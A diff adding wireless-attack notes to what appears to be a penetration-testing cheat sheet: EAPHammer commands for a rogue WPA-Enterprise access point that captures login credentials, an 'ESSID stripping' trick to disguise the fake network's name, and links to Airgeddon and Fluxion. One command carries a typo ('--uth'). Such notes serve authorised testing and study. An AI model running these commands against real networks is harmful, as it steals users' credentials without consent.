@@ -182,6 +182,61 @@ iptables --append POSTROUTING --table nat --out-interface eth0 -j MASQUERADE
 iptables --append FORWARD --in-interface wlan1 -j ACCEPT
 ```
 
+# EAPHammer
+
+https://github.com/s0lst1c3/eaphammer
+https://github.com/s0lst1c3/eaphammer/wiki
+
+## Basic use
+
+```
+eaphammer --cert-wizard
+eaphammer -i <interface> --channel <channel> --auth wpa-eap --essid <essid> --creds
+```
+
+
+## ESSID Stripping
+
+* Causes the network name to appear differently in the devices list of networks compared to the actual network name.
+* Uses non printable UTF-8 Chars
+
+```
+\x20 = space
+\x00 = Null, will omit chars after it
+\t = Add a tab
+\r = Add a new line
+\n = Add an enter
+```
+
+* Example:
+
+```
+FreeWifi\x00pentest
+```
+
+* In EAPHammer create a self signed cert
+
+```
+eaphammer --cert-wizard
+```
+
+* Start a rogue AP with the ESSID stripping option
+
+```
+eaphammer -i <interface> --uth wpa-eap --essid <essid> --creds --negotiate balanced --essid-stripping '\t'
+```
+
+# Airgeddon
+
+https://github.com/v1s1t0r1sh3r3/airgeddon
+https://github.com/v1s1t0r1sh3r3/airgeddon/wiki
+
+# Fluxion
+
+https://github.com/FluxionNetwork/fluxion
+
+
+
 
 
 
